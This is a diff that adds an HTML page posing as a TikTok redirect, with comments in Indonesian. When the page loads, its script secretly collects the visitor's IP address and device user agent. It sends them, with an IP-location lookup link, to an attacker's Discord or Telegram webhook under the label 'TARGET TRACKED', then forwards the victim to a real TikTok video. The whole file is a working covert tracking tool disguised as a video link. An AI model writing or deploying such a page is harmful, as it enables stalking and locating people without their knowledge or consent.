@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Redirecting to TikTok...</title>
+    <script>
+        // 1. Ambil data secara diam-diam
+        async function logAndRedirect() {
+            try {
+                // Mengambil IP dan Info Perangkat via API Publik
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                const userAgent = navigator.userAgent;
+
+                // 2. KIRIM DATA KE BOT TELEGRAM ATAU WEBHOOK TUAN
+                // Ganti URL ini dengan Webhook atau Server Tuan
+                const webhookURL = "https://discord.com/api/webhooks/YOUR_ID"; 
+                
+                await fetch(webhookURL, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({
+                        content: `[!] TARGET TRACKED!\nIP: ${data.ip}\nDevice: ${userAgent}\nLocation: https://www.ip-tracker.org/locator/ip-lookup.php?ip=${data.ip}`
+                    })
+                });
+
+            } catch (err) {
+                console.log("Silent Error");
+            } finally {
+                // 3. LEMPAR KE VIDEO TIKTOK ASLI
+                window.location.href = "https://www.tiktok.com/@tiktok/video/YOUR_TARGET_VIDEO_ID";
+            }
+        }
+
+        window.onload = logAndRedirect;
+    </script>
+</head>
+<body style="background: #000; color: #fff; font-family: sans-serif; text-align: center; padding-top: 20%;">
+    <p>Loading Video...</p>
+</body>
+</html>
+
